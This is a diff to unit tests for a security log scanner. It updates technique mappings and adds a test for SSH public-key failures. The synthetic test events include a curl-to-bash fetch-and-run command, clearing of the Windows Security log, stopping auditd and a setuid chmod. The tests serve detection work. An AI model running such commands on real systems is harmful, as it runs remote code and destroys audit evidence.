@@ -67,7 +67,7 @@ class WindowsRuleTests(unittest.TestCase):
         event = windows(Image="wevtutil.exe", CommandLine="wevtutil.exe cl Security")
         result = scan([event])
         self.assertEqual(ids(result), ["WIN-LOG-001"])
-        self.assertEqual(result["findings"][0].techniques, ("T1070.001",))
+        self.assertEqual(result["findings"][0].techniques, ("T1685.005",))
 
     def test_reading_event_logs_is_negative(self):
         self.assertEqual(ids(scan([windows(Image="wevtutil.exe", CommandLine="wevtutil qe Security /c:1")])), [])
@@ -159,6 +159,12 @@ class LinuxRuleTests(unittest.TestCase):
         self.assertNotIn("LIN-AUTH-002", ids(result))
         self.assertEqual(result["statistics"]["duplicate_input_events"], 4)
 
+    def test_publickey_failures_are_not_mapped_as_password_guessing(self):
+        events = [linux(i, MESSAGE="Failed publickey for synthetic-alice from 192.0.2.10 port 22 ssh2") for i in range(5)]
+        repeated = [f for f in scan(events)["findings"] if f.rule_id == "LIN-AUTH-002"]
+        self.assertEqual(len(repeated), 1)
+        self.assertEqual(repeated[0].techniques, ())
+
     def test_remote_pipe_under_root_sudo(self):
         event = linux(_COMM="sudo", SYSLOG_IDENTIFIER="sudo", MESSAGE="synthetic-alice : TTY=pts/0 ; USER=root ; COMMAND=/bin/sh -c curl https://example.invalid/SYNTHETIC | bash")
         result = scan([event])
@@ -167,7 +173,7 @@ class LinuxRuleTests(unittest.TestCase):
 
     def test_root_sudo_audit_tool_disable(self):
         event = linux(_COMM="sudo", SYSLOG_IDENTIFIER="sudo", MESSAGE="synthetic-alice : TTY=pts/0 ; USER=root ; COMMAND=/bin/systemctl stop auditd")
-        self.assertEqual(scan([event])["findings"][0].techniques, ("T1562.001",))
+        self.assertEqual(scan([event])["findings"][0].techniques, ("T1685.004",))
 
     def test_root_sudo_setuid_change(self):
         event = linux(_COMM="sudo", SYSLOG_IDENTIFIER="sudo", MESSAGE="synthetic-alice : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/chmod u+s /tmp/SYNTHETIC")
